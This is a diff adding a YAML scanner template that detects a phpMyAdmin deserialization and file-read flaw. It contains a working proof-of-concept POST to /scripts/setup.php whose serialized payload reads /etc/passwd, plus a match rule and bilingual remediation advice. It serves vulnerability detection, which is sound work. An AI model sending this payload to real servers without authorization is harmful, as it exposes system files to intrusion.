@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2971
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /scripts/setup.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: action=test&configuration=O:10:"PMA\_Config":1:{s:6:"source",s:11:"/etc/passwd";}
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:
+      :0:0:
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - phpmyadmin
+Tags:
+  - path-traversal
+  - deserialization
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: phpmyadmin 反序列化漏洞（WooYun-2016-199433）
+    Description: |-
+      \ 本文由 \简悦 SimpRead\ 转码， 原文地址 \www.cnblogs.com\
+      路径穿越/文件读取读取特征文件（etc/passwd），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: phpmyadmin 反序列化漏洞（WooYun-2016-199433）
+  en:
+    Name: phpmyadmin Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (etc/passwd); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: phpmyadmin
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
